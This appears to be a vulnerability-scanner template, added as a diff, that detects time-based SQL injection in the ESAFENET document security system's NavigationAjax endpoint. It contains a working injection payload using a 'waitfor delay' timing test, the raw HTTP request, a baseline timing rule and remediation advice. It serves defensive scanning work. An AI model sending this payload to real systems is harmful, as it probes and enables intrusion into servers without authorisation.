@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0107
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /CDGServer3/js/../NavigationAjax
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: command=nav&id=-999'1--+&name=&openId=
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /CDGServer3/js/../NavigationAjax
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: command=nav&id=-999'waitfor delay '0:0:3'--+&name=&openId=
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿赛通电子文档安全管理系统NavigationAjax接口存在SQL注入漏洞
+    Description: "```\nPOST /CDGServer3/js/../NavigationAjax HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36\nContent-Type: application/x-www-form-urlencoded\n\ncommand=nav&id=-999'waitfor delay '0:0:3'--+&name=&openId=\n```\n\n![image](https://github.com/wy876/POC/assets/139549762/8bb3c1c9-a38d-475a-9162-8ad5de56b03f)\n【判定依据（耗时基线）】第二步带延时 payload（`waitfor delay '0:0:3'`），耗时 ≥ 第一步基线耗时 + 4000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。\n目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。"
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: ESAFENET Electronic Document Security Management System NavigationAjax Interface SQL Injection Vulnerability
+    Description: "```\nPOST /CDGServer3/js/../NavigationAjax HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36\nContent-Type: application/x-www-form-urlencoded\n\ncommand=nav&id=-999'waitfor delay '0:0:3'--+&name=&openId=\n```\n\n![image](https://github.com/wy876/POC/assets/139549762/8bb3c1c9-a38d-475a-9162-8ad5de56b03f)\n[Judgment basis (time-based baseline)] The second step carries a time-delay payload (`waitfor delay '0:0:3'`); judgment is made when the elapsed time ≥ step-one baseline elapsed time + 4000ms. Use the **measured elapsed time of non-injected requests within the same scan** as the baseline, adapting to the target and network (a fixed absolute threshold will inevitably produce false positives on slow networks).\nTarget-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target."
+    Solution: Use parameterized queries/prepared statements; perform type and whitelist validation on input; grant database accounts least privilege; apply rate limiting and timeout controls to the interface (to reduce the impact of heavy-load injection).
+    AffectedProducts: The corpus does not specify a specific version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
